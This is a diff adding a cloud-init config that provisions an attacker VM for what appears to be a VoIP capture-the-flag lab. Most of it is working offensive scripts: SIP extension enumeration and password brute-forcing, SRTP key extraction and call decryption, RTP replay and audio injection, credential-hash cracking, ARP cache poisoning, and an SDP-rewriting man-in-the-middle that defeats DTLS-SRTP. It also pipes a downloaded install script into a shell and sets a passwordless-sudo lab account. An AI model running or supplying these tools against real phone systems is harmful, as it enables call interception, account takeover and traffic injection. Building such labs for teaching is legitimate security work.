@@ -1,0 +1,518 @@
+#cloud-config
+# Attacker / red-team box for the Asterisk CTF lab.
+# Role: SIP enumeration + auth cracking, SRTP decryption via BOTH paths —
+# SDES keys from signaling (easy) and DTLS-SRTP keyed from secrets cracked out
+# of the CTI logs (hard) — and RTP/SRTP replay. Earns the attack-path flags.
+hostname: attacker
+manage_etc_hosts: true
+
+users:
+  - name: ctf
+    gecos: CTF operator
+    groups: [sudo]
+    sudo: ALL=(ALL) NOPASSWD:ALL
+    lock_passwd: false
+    plain_text_passwd: ctf   # lab-only credential (ctf / ctf)
+    shell: /bin/bash
+chpasswd:
+  expire: false
+ssh_pwauth: true
+
+package_update: true
+packages:
+  - nmap
+  - sngrep
+  - tshark
+  - sox
+  - python3
+  - python3-pip
+  - python3-scapy
+  - python3-venv
+  - git
+  - build-essential
+  - cmake
+  - pkg-config
+  - libsrtp2-dev
+  - libpcap-dev
+  - jq
+  - sipp
+  - john
+  - hashcat
+  - wordlists
+  - openssl
+  - iptables
+  - curl
+  - ca-certificates
+
+write_files:
+  # ----- SIP enumeration + auth cracking --------------------------------
+  - path: /opt/ctf/sip-enum.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Flag stages: "recon" + SIP auth "crack".
+      # usage: sip-enum.sh <target-ip> [extension-range] [wordlist]
+      set -euo pipefail
+      T="${1:-10.13.37.10}"
+      RANGE="${2:-100-130}"
+      WL="${3:-/opt/ctf/pins.txt}"
+      echo "== nmap SIP fingerprint =="
+      nmap -sU -p 5060 --script sip-methods,sip-enum-users "$T" || true
+      echo; echo "== svmap: find SIP devices =="
+      svmap "$T" || true
+      echo; echo "== svwar: enumerate valid extensions ($RANGE) =="
+      svwar -e "$RANGE" "$T" || true
+      echo; echo "== svcrack: brute auth on discovered exts (wordlist: $WL) =="
+      [ -f "$WL" ] || seq -w 0000 0009 > "$WL"
+      svcrack -e "$RANGE" -d "$WL" "$T" || true
+
+  # ----- SRTP decryption from a captured SDES key (EASY path, stage 5a) -
+  - path: /opt/ctf/srtp-crack.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Flag stage 5a (EASY): "crack the SRTP" via SDES.
+      # Pulls the SDES master key from a=crypto in the captured SDP, then
+      # decrypts the SRTP media into a cleartext RTP pcap you can play back.
+      # For the HARD path (DTLS-SRTP keyed via secrets in CTI logs) use
+      # cti-crack.sh then srtp-dtls-decrypt.sh (stage 5b).
+      # usage: srtp-crack.sh <capture.pcap> [outdir]
+      set -euo pipefail
+      PCAP="${1:?usage: srtp-crack.sh <capture.pcap> [outdir]}"
+      OUTD="${2:-./srtp-out}"; mkdir -p "$OUTD"
+
+      echo "== a=crypto SDES key material in signaling =="
+      KEYS=$(tshark -r "$PCAP" -Y sdp -T fields -e sdp.sdp_attr 2>/dev/null \
+             | tr ';' '\n' | grep -i 'crypto' || true)
+      echo "${KEYS:-"(none found — media may be DTLS-SRTP, not SDES)"}"
+      # SDES line looks like:  a=crypto:1 AES_CM_128_HMAC_SHA1_80 inline:<base64>
+      B64=$(printf '%s\n' "$KEYS" | grep -oE 'inline:[A-Za-z0-9+/=]+' | head -n1 | cut -d: -f2 || true)
+      if [ -z "$B64" ]; then
+        echo "No inline SDES key recovered; stopping."; exit 1
+      fi
+      echo "recovered inline key (base64): $B64"
+
+      echo; echo "== decrypting SRTP with srtp-decrypt =="
+      # srtp-decrypt (gteissier) consumes a text hexdump of the SRTP packets.
+      tshark -r "$PCAP" -Y "rtp or srtp" -T fields -e frame.time_epoch -e data 2>/dev/null \
+        > "$OUTD/srtp.hex" || true
+      if command -v srtp-decrypt >/dev/null 2>&1; then
+        srtp-decrypt -k "$B64" < "$OUTD/srtp.hex" > "$OUTD/decrypted.txt" 2>"$OUTD/decrypt.log" || \
+          { echo "srtp-decrypt failed; see $OUTD/decrypt.log"; exit 1; }
+        text2pcap -t "%s." -u 10000,10000 "$OUTD/decrypted.txt" "$OUTD/decrypted.pcap"
+        echo "cleartext RTP -> $OUTD/decrypted.pcap"
+        echo "Now extract audio:  /opt/ctf/extract-media.sh $OUTD/decrypted.pcap $OUTD"
+      else
+        echo "srtp-decrypt not installed; run /opt/ctf/install-extra.sh"
+      fi
+
+  # ----- offline media extraction (same logic as the dumper) ------------
+  - path: /opt/ctf/extract-media.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      set -euo pipefail
+      PCAP="${1:?usage: extract-media.sh <file.pcap> [outdir]}"
+      OUTD="${2:-./media-out}"; mkdir -p "$OUTD"
+      tshark -r "$PCAP" -q -z rtp,streams 2>/dev/null || true
+      mapfile -t SSRCS < <(tshark -r "$PCAP" -Y rtp -T fields -e rtp.ssrc 2>/dev/null | sort -u | grep .)
+      i=0
+      for s in "${SSRCS[@]}"; do
+        raw="$OUTD/stream-$i.raw"
+        tshark -r "$PCAP" -Y "rtp.ssrc==$s" -T fields -e rtp.payload 2>/dev/null \
+          | tr -d '\n:' | xxd -r -p > "$raw" || true
+        [ -s "$raw" ] && sox -t ul -r 8000 -c 1 "$raw" "$OUTD/stream-$i.wav" 2>/dev/null \
+          && echo "  -> $OUTD/stream-$i.wav (assumed PCMU/8k)"
+        i=$((i+1))
+      done
+
+  # ----- RTP / SRTP replay ----------------------------------------------
+  - path: /opt/ctf/rtp-replay.py
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env python3
+      """Flag stage: "replay the message".
+
+      raw   : resend captured UDP/RTP (or SRTP, byte-for-byte) at the target.
+              Demonstrates a replay attack; works on SRTP when the receiver
+              has no replay protection / SRTP index enforcement.
+      inject: stream fresh cleartext RTP built from a WAV file.
+
+      usage:
+        rtp-replay.py raw    --pcap cap.pcap --dst 10.13.37.10 --dport 10000 [--sport 40000]
+        rtp-replay.py inject --wav msg.wav   --dst 10.13.37.10 --dport 10000 [--sport 40000] [--pt 0]
+      """
+      import argparse, socket, struct, time, sys
+
+      def replay_raw(pcap, dst, dport, sport):
+          from scapy.all import rdpcap, UDP, Raw
+          pkts = [p for p in rdpcap(pcap) if p.haslayer(UDP) and p.haslayer(Raw)]
+          if not pkts:
+              sys.exit("no UDP payloads in pcap")
+          s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+          s.bind(("0.0.0.0", sport))
+          print(f"replaying {len(pkts)} payloads -> {dst}:{dport}")
+          last = None
+          for p in pkts:
+              if last is not None:
+                  time.sleep(max(0.0, float(p.time) - last))
+              last = float(p.time)
+              s.sendto(bytes(p[Raw].load), (dst, dport))
+          print("done")
+
+      def inject(wav, dst, dport, sport, pt):
+          import wave, audioop
+          w = wave.open(wav, "rb")
+          assert w.getsampwidth() == 2 and w.getframerate() == 8000, "need 16-bit/8kHz mono WAV"
+          s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+          s.bind(("0.0.0.0", sport))
+          seq, ts, ssrc = 0, 0, 0x1337CAFE
+          print(f"injecting RTP (pt={pt}) -> {dst}:{dport}")
+          while True:
+              frame = w.readframes(160)          # 20ms @ 8kHz
+              if not frame: break
+              pcmu = audioop.lin2ulaw(frame, 2)  # pt 0 = PCMU
+              hdr = struct.pack("!BBHII", 0x80, pt & 0x7f, seq & 0xffff, ts & 0xffffffff, ssrc)
+              s.sendto(hdr + pcmu, (dst, dport))
+              seq += 1; ts += 160
+              time.sleep(0.02)
+          print("done")
+
+      if __name__ == "__main__":
+          ap = argparse.ArgumentParser()
+          sub = ap.add_subparsers(dest="mode", required=True)
+          r = sub.add_parser("raw");    r.add_argument("--pcap", required=True)
+          j = sub.add_parser("inject"); j.add_argument("--wav", required=True); j.add_argument("--pt", type=int, default=0)
+          for p in (r, j):
+              p.add_argument("--dst", required=True); p.add_argument("--dport", type=int, required=True)
+              p.add_argument("--sport", type=int, default=40000)
+          a = ap.parse_args()
+          if a.mode == "raw": replay_raw(a.pcap, a.dst, a.dport, a.sport)
+          else: inject(a.wav, a.dst, a.dport, a.sport, a.pt)
+
+  # ----- CTI / SIP credential hash cracking -----------------------------
+  - path: /opt/ctf/cti-crack.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Recover SIP/CTI account credentials by cracking hashes seen in the CTI
+      # logs or SIP digest exchanges (john, fallback hashcat).
+      # NOTE: Kimi ruled the DTLS-SRTP path must be realistic with NO key leak,
+      # so this does NOT yield SRTP keys. DTLS-SRTP is attacked by active MITM
+      # (tool pending scope decision), not by cracking a logged hash.
+      #
+      # Input may be a logfile OR a pcap of cleartext AMI/ARI (TCP 5038/8088).
+      # usage: cti-crack.sh <logfile|pcap> [wordlist]
+      set -euo pipefail
+      SRC="${1:?usage: cti-crack.sh <logfile|pcap> [wordlist]}"
+      WL="${2:-/usr/share/wordlists/rockyou.txt}"
+      WORK="$(mktemp -d)"; TXT="$WORK/cti.txt"
+
+      # If given a pcap, reassemble cleartext AMI/ARI text first.
+      if file "$SRC" | grep -qi pcap; then
+        echo "[cti] extracting cleartext AMI/ARI text from pcap"
+        tshark -r "$SRC" -Y "tcp.port==5038 or tcp.port==8088" \
+          -T fields -e text 2>/dev/null > "$TXT" || true
+        tshark -r "$SRC" -q -z follow,tcp,ascii,0 2>/dev/null >> "$TXT" || true
+      else
+        cp "$SRC" "$TXT"
+      fi
+
+      echo "[cti] scanning for hash candidates"
+      HASHES="$WORK/hashes.txt"
+      # Common leak shapes: bare MD5/SHA1/SHA256, bcrypt, SIP MD5 digest tokens.
+      grep -oiE '\$2[aby]\$[0-9]{2}\$[./A-Za-z0-9]{53}|[a-f0-9]{64}|[a-f0-9]{40}|[a-f0-9]{32}' \
+        "$TXT" | sort -u > "$HASHES" || true
+      n=$(wc -l < "$HASHES" 2>/dev/null || echo 0)
+      echo "[cti] $n candidate hash(es):"; sed 's/^/    /' "$HASHES" || true
+      [ "$n" -gt 0 ] || { echo "[cti] none found — check the log format (see docs/FLAGS.md)"; exit 1; }
+
+      [ -f "$WL" ] || WL=/usr/share/wordlists/rockyou.txt.gz
+      [ -f "$WL" ] && case "$WL" in *.gz) gunzip -kf "$WL"; WL="${WL%.gz}";; esac
+      echo "[cti] cracking with john (wordlist: $WL)"
+      john --wordlist="$WL" "$HASHES" 2>/dev/null || true
+      john --show "$HASHES" 2>/dev/null || true
+      echo "[cti] (if john could not autodetect, try: hashcat -m <mode> $HASHES $WL --force)"
+      echo "[cti] use recovered SIP creds for registration/enumeration follow-ups"
+
+  # ----- SRTP decryptor given key material (SDES / MITM-leg helper) -----
+  - path: /opt/ctf/srtp-dtls-decrypt.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Decrypt SRTP media WHEN key material is already in hand (SDES path, or
+      # captured off a MITM leg). NOTE: per Kimi's no-leak ruling this is NOT by
+      # itself the DTLS-SRTP 5b solution — those keys come from an active MITM
+      # (tool pending scope decision). Two input styles:
+      #   --keylog FILE    a DTLS (pre-)master-secret keylog -> tshark derives
+      #                    the SRTP keys from the captured handshake and decodes.
+      #   --srtp-key B64   an already-exported SRTP master key|salt (base64)
+      #                    -> decrypt directly with srtp-decrypt.
+      # usage: srtp-dtls-decrypt.sh <capture.pcap> (--keylog F | --srtp-key B64) [outdir]
+      set -euo pipefail
+      PCAP="${1:?usage: srtp-dtls-decrypt.sh <pcap> (--keylog F|--srtp-key B64) [outdir]}"; shift
+      KEYLOG=""; SKEY=""; OUTD="./dtls-out"
+      while [ $# -gt 0 ]; do case "$1" in
+        --keylog) KEYLOG="$2"; shift 2;;
+        --srtp-key) SKEY="$2"; shift 2;;
+        *) OUTD="$1"; shift;;
+      esac; done
+      mkdir -p "$OUTD"
+
+      if [ -n "$KEYLOG" ]; then
+        echo "[dtls] decoding DTLS-SRTP using keylog $KEYLOG"
+        # Wireshark/tshark derive SRTP keys from the DTLS handshake given the
+        # (pre-)master secret keylog, then expose the decrypted RTP.
+        tshark -r "$PCAP" -o "tls.keylog_file:$KEYLOG" \
+          -o "rtp.heuristic_rtp:TRUE" -O srtp,rtp 2>/dev/null | head -n 80 || true
+        echo "[dtls] export decrypted RTP payloads -> $OUTD/decrypted.raw"
+        tshark -r "$PCAP" -o "tls.keylog_file:$KEYLOG" -Y rtp \
+          -T fields -e rtp.payload 2>/dev/null | tr -d '\n:' | xxd -r -p > "$OUTD/decrypted.raw" || true
+        [ -s "$OUTD/decrypted.raw" ] && sox -t ul -r 8000 -c 1 "$OUTD/decrypted.raw" "$OUTD/stream.wav" 2>/dev/null \
+          && echo "[dtls] -> $OUTD/stream.wav (assumed PCMU/8k)"
+      elif [ -n "$SKEY" ]; then
+        echo "[dtls] decrypting with exported SRTP key via srtp-decrypt"
+        tshark -r "$PCAP" -Y "rtp or srtp" -T fields -e frame.time_epoch -e data 2>/dev/null > "$OUTD/srtp.hex" || true
+        command -v srtp-decrypt >/dev/null 2>&1 || { echo "run install-extra.sh first"; exit 1; }
+        srtp-decrypt -k "$SKEY" < "$OUTD/srtp.hex" > "$OUTD/decrypted.txt" 2>"$OUTD/decrypt.log" \
+          && text2pcap -t "%s." -u 10000,10000 "$OUTD/decrypted.txt" "$OUTD/decrypted.pcap" \
+          && echo "[dtls] cleartext RTP -> $OUTD/decrypted.pcap (run extract-media.sh on it)"
+      else
+        echo "need --keylog FILE or --srtp-key B64"; exit 1
+      fi
+
+  # ===== REALISTIC DTLS-SRTP ACTIVE MITM (stage 5b, no key leak) =========
+  # Primitives for the genuine attack: DTLS-SRTP is secure against PASSIVE
+  # capture (ECDHE forward secrecy), but the SDP a=fingerprint travels over
+  # UNAUTHENTICATED cleartext SIP, so an on-path attacker can swap it and
+  # terminate DTLS on both legs. These tools implement that.
+  # !! Validate/harden on a live lab boot — see docs/TESTING.md. !!
+  - path: /opt/ctf/mitm/arpspoof.py
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env python3
+      # Put the attacker on-path between two hosts by ARP cache poisoning.
+      # usage: sudo arpspoof.py <victim-a> <victim-b> [iface]   (Ctrl-C restores)
+      import sys, time, signal
+      from scapy.all import ARP, Ether, srp, sendp, conf
+      a, b = sys.argv[1], sys.argv[2]
+      iface = sys.argv[3] if len(sys.argv) > 3 else "lab0"
+      conf.iface = iface
+      def mac(ip):
+          ans, _ = srp(Ether(dst="ff:ff:ff:ff:ff:ff")/ARP(pdst=ip), timeout=2, retry=2, verbose=0)
+          for _, r in ans: return r.hwsrc
+          sys.exit(f"no ARP reply from {ip}")
+      ma, mb = mac(a), mac(b)
+      me = Ether().src
+      print(f"[arp] {a}({ma}) <-> {b}({mb}) via {iface}; forwarding as {me}")
+      def poison():
+          sendp(Ether(dst=ma)/ARP(op=2, psrc=b, pdst=a, hwdst=ma), verbose=0)
+          sendp(Ether(dst=mb)/ARP(op=2, psrc=a, pdst=b, hwdst=mb), verbose=0)
+      def restore(*_):
+          for _ in range(3):
+              sendp(Ether(dst=ma)/ARP(op=2, psrc=b, pdst=a, hwsrc=mb, hwdst=ma), verbose=0)
+              sendp(Ether(dst=mb)/ARP(op=2, psrc=a, pdst=b, hwsrc=ma, hwdst=mb), verbose=0)
+          print("\n[arp] restored"); sys.exit(0)
+      signal.signal(signal.SIGINT, restore)
+      print("[arp] poisoning every 2s (enable IP forward: sysctl -w net.ipv4.ip_forward=1)")
+      while True: poison(); time.sleep(2)
+  - path: /opt/ctf/mitm/sip-mitm.py
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env python3
+      # Transparent SIP/SDP rewriter. Sits between caller and target (use with
+      # arpspoof.py + an iptables REDIRECT of UDP/5060 to this proxy's port) and
+      # rewrites the SDP a=fingerprint to the attacker's DTLS cert fingerprint,
+      # plus c=/m= to steer media to the local DTLS bridge. This is the step that
+      # defeats DTLS-SRTP: the endpoints end up trusting the attacker's cert.
+      # usage: sip-mitm.py --target 10.13.37.10 --listen 0.0.0.0:5070 \
+      #                    --mediahost 10.13.37.30 --fingerprint <sha-256-hex>
+      import argparse, socket, re
+      ap = argparse.ArgumentParser()
+      ap.add_argument("--target", required=True)
+      ap.add_argument("--listen", default="0.0.0.0:5070")
+      ap.add_argument("--mediahost", required=True)
+      ap.add_argument("--fingerprint", required=True, help="attacker DTLS cert SHA-256, colon-hex")
+      a = ap.parse_args()
+      host, port = a.listen.split(":"); port = int(port)
+      s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.bind((host, port))
+      print(f"[sip-mitm] :{port} <-> target {a.target}:5060; fp-> {a.fingerprint}")
+      client = None
+      def rewrite(sdp: bytes) -> bytes:
+          t = sdp.decode(errors="replace")
+          t = re.sub(r"a=fingerprint:\S+ \S+", f"a=fingerprint:sha-256 {a.fingerprint}", t)
+          t = re.sub(r"c=IN IP4 \S+", f"c=IN IP4 {a.mediahost}", t)
+          return t.encode()
+      while True:
+          data, src = s.recvfrom(65535)
+          if b"\r\n\r\n" in data and b"v=0" in data:
+              head, _, body = data.partition(b"\r\n\r\n")
+              data = head + b"\r\n\r\n" + rewrite(body)
+          if src[0] == a.target:                      # from target -> back to caller
+              if client: s.sendto(data, client)
+          else:                                        # from caller -> to target
+              client = src; s.sendto(data, (a.target, 5060))
+  - path: /opt/ctf/mitm/dtls-keyexport.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Stand up an attacker DTLS-SRTP endpoint and export the negotiated SRTP
+      # keying material. Print our cert fingerprint (feed to sip-mitm.py) and,
+      # after a handshake, the exported SRTP master key|salt for srtp-decrypt.
+      # usage: dtls-keyexport.sh fingerprint              # print our cert SHA-256
+      #        dtls-keyexport.sh serve <listen-port>      # DTLS server leg
+      #        dtls-keyexport.sh connect <host> <port>    # DTLS client leg
+      set -euo pipefail
+      CERT=/opt/ctf/mitm/mitm.pem
+      [ -f "$CERT" ] || openssl req -x509 -newkey ec -pkeyopt ec_paramgen_curve:prime256v1 \
+        -keyout "$CERT" -out "$CERT" -days 3650 -nodes -subj "/CN=ctf-mitm" >/dev/null 2>&1
+      case "${1:?serve|connect|fingerprint}" in
+        fingerprint)
+          openssl x509 -in "$CERT" -noout -fingerprint -sha256 | sed 's/.*=//' ;;
+        serve)
+          exec openssl s_server -dtls1_2 -cert "$CERT" -key "$CERT" -accept "${2:?port}" \
+            -use_srtp SRTP_AES128_CM_SHA1_80 -keymatexport EXTRACTOR-dtls_srtp -keymatexportlen 60 -quiet ;;
+        connect)
+          exec openssl s_client -dtls1_2 -connect "${2:?host}:${3:?port}" \
+            -use_srtp SRTP_AES128_CM_SHA1_80 -keymatexport EXTRACTOR-dtls_srtp -keymatexportlen 60 -quiet ;;
+        *) echo "serve|connect|fingerprint"; exit 1 ;;
+      esac
+  - path: /opt/ctf/mitm/run-mitm.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Guided orchestrator for the stage-5b active MITM. Walks the operator
+      # through the real attack; each step is a real tool, not a shortcut.
+      # Advanced students can run the steps by hand (see docs/FLAGS.md 5b).
+      set -euo pipefail
+      IFACE="${IFACE:-lab0}"; CALLER="${CALLER:-10.13.37.20}"; TARGET="${TARGET:-10.13.37.10}"
+      ME="${ME:-10.13.37.30}"
+      echo "== stage 5b: active DTLS-SRTP MITM =="
+      echo "1) our DTLS cert fingerprint:"
+      FP="$(/opt/ctf/mitm/dtls-keyexport.sh fingerprint)"; echo "   $FP"
+      echo "2) go on-path (new terminal): sudo /opt/ctf/mitm/arpspoof.py $CALLER $TARGET $IFACE"
+      echo "   and enable forwarding:     sudo sysctl -w net.ipv4.ip_forward=1"
+      echo "3) redirect SIP to the proxy: sudo iptables -t nat -A PREROUTING -p udp --dport 5060 -j REDIRECT --to 5070"
+      echo "4) run the SDP rewriter:      sudo /opt/ctf/mitm/sip-mitm.py --target $TARGET --listen 0.0.0.0:5070 --mediahost $ME --fingerprint $FP"
+      echo "5) bridge DTLS + export keys: dtls-keyexport.sh serve/connect on the media ports (prints SRTP key|salt)"
+      echo "6) decrypt with the leg key:  /opt/ctf/srtp-dtls-decrypt.sh <mitm-capture.pcap> --srtp-key <exported-b64>"
+      echo "Then extract-media.sh for the flag audio. See docs/FLAGS.md and docs/HINTS.md."
+
+  # ===== LOCAL MODELS (offline analysis; grounded + verifiable) =========
+  - path: /opt/ctf/install-models.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Install LOCAL models for fully-offline analysis (provision-time; needs
+      # internet). All inference later runs on the VM with NO network.
+      # PROFILE: none | whisper | full   (export CTF_MODELS to override)
+      #   whisper = speech-to-text for the flag audio (small, ~150MB)
+      #   full    = whisper + an ollama LLM analyst/hint engine (~2GB)
+      set -euo pipefail
+      PROFILE="${CTF_MODELS:-whisper}"
+      echo "[models] profile=$PROFILE"
+      [ "$PROFILE" = none ] && { echo "[models] skipped"; exit 0; }
+      WD=/opt/ctf/models/whisper.cpp
+      if [ ! -d "$WD" ]; then
+        mkdir -p /opt/ctf/models
+        git clone --depth 1 https://github.com/ggml-org/whisper.cpp "$WD"
+        cmake -S "$WD" -B "$WD/build" -DCMAKE_BUILD_TYPE=Release >/dev/null
+        cmake --build "$WD/build" -j >/dev/null
+        bash "$WD/models/download-ggml-model.sh" base.en
+      fi
+      echo "[models] whisper ready"
+      if [ "$PROFILE" = full ]; then
+        command -v ollama >/dev/null 2>&1 || curl -fsSL https://ollama.com/install.sh | sh
+        (systemctl enable --now ollama 2>/dev/null) || (nohup ollama serve >/var/log/ollama.log 2>&1 &)
+        sleep 4
+        ollama pull "${CTF_LLM:-qwen2.5:3b}"
+        echo "[models] ollama + ${CTF_LLM:-qwen2.5:3b} ready"
+      fi
+  - path: /opt/ctf/transcribe.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Local speech-to-text for the flag audio (whisper.cpp, fully offline).
+      # VERIFY: keep the WAV and listen — the transcript is a model output.
+      # usage: transcribe.sh <file.wav>
+      set -euo pipefail
+      WAV="${1:?usage: transcribe.sh <file.wav>}"
+      WD=/opt/ctf/models/whisper.cpp
+      BIN="$WD/build/bin/whisper-cli"; [ -x "$BIN" ] || BIN="$WD/build/bin/main"
+      [ -x "$BIN" ] || BIN="$(command -v whisper-cli || true)"
+      MODEL="$(ls "$WD"/models/ggml-*.bin 2>/dev/null | head -n1 || true)"
+      { [ -x "$BIN" ] && [ -n "$MODEL" ]; } || { echo "whisper not installed (provision with CTF_MODELS=whisper|full)"; exit 1; }
+      tmp="$(mktemp --suffix=.wav)"; sox "$WAV" -r 16000 -c 1 "$tmp" 2>/dev/null || cp "$WAV" "$tmp"
+      echo "== transcript (verify against the audio: $WAV) =="
+      "$BIN" -m "$MODEL" -f "$tmp" -nt 2>/dev/null
+      rm -f "$tmp"
+  - path: /opt/ctf/analyst.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Local-LLM analyst (needs CTF_MODELS=full). GROUNDED: prints the raw
+      # tshark facts FIRST, then the model's reading, so you verify/correct the
+      # model rather than trust it. usage: analyst.sh <pcap>
+      set -euo pipefail
+      PCAP="${1:?usage: analyst.sh <pcap>}"
+      FACTS="$(/opt/ctf/sip-summary.sh "$PCAP" 2>/dev/null || true)"
+      echo "===== GROUND TRUTH (verify the model against this) ====="
+      printf '%s\n' "$FACTS"
+      echo "===== LOCAL MODEL ANALYSIS ====="
+      command -v ollama >/dev/null 2>&1 || { echo "(ollama not installed; provision with CTF_MODELS=full)"; exit 0; }
+      MODEL="${CTF_LLM:-qwen2.5:3b}"
+      printf 'You are a VoIP pentest tutor. Using ONLY these captured facts, explain what is happening and suggest the single next step. Never invent IPs, keys or extensions.\n\nFACTS:\n%s\n' "$FACTS" \
+        | ollama run "$MODEL" 2>/dev/null || echo "(model run failed)"
+      echo; echo "(Treat the analysis as a hint; verify every value against GROUND TRUTH above.)"
+
+  # ----- build/install the pieces not in apt ----------------------------
+  - path: /opt/ctf/install-extra.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      # Run ONCE during provisioning (needs internet). Installs sipvicious and
+      # builds srtp-decrypt against libsrtp2.
+      set -euo pipefail
+      # sipvicious (svmap/svwar/svcrack) in an isolated venv on PATH
+      python3 -m venv /opt/sipvicious-venv
+      /opt/sipvicious-venv/bin/pip install --no-input sipvicious
+      for t in svmap svwar svcrack svreport svcrash; do
+        ln -sf /opt/sipvicious-venv/bin/$t /usr/local/bin/$t 2>/dev/null || true
+      done
+      # srtp-decrypt (SDES SRTP decryptor)
+      if [ ! -x /usr/local/bin/srtp-decrypt ]; then
+        git clone --depth 1 https://github.com/gteissier/srtp-decrypt /tmp/srtp-decrypt
+        make -C /tmp/srtp-decrypt
+        install -m0755 /tmp/srtp-decrypt/srtp-decrypt /usr/local/bin/srtp-decrypt
+      fi
+      echo "extra tools installed: svmap/svwar/svcrack, srtp-decrypt"
+
+  # ----- provisioning self-test (parsed by lab.sh verify) ---------------
+  - path: /opt/ctf/selftest.sh
+    permissions: '0755'
+    content: |
+      #!/usr/bin/env bash
+      ok=1
+      for c in nmap tshark sox svmap svcrack srtp-decrypt john hashcat openssl iptables python3; do
+        if command -v "$c" >/dev/null 2>&1; then s=ok; else s=MISSING; ok=0; fi
+        printf 'attacker-dep %s=%s\n' "$c" "$s"
+      done
+      python3 -c 'import scapy' 2>/dev/null && echo 'attacker-dep scapy=ok' || { echo 'attacker-dep scapy=MISSING'; ok=0; }
+      [ "$ok" = 1 ] && echo 'CTF-SELFTEST attacker RESULT=OK' || echo 'CTF-SELFTEST attacker RESULT=FAIL'
+
+runcmd:
+  - [ mkdir, -p, /opt/ctf ]
+  - [ bash, /opt/ctf/install-extra.sh ]
+  # Local models (offline analysis). Default profile=whisper; set CTF_MODELS=full
+  # for the LLM analyst, or none to keep the image minimal.
+  - [ bash, -lc, "CTF_MODELS=${CTF_MODELS:-whisper} /opt/ctf/install-models.sh || echo '[models] install skipped/failed (non-fatal)'" ]
+  - [ bash, /opt/ctf/selftest.sh ]
+  - [ bash, -lc, "echo 'Attacker ready. Tools in /opt/ctf (+ mitm/). See the READMEs.' > /etc/motd" ]
+
+final_message: "Attacker provisioned. Tools in /opt/ctf."
+
+# Self-terminate the PROVISION boot so the orchestrator knows setup is done.
+power_state:
+  mode: poweroff
+  timeout: 600
+  condition: true
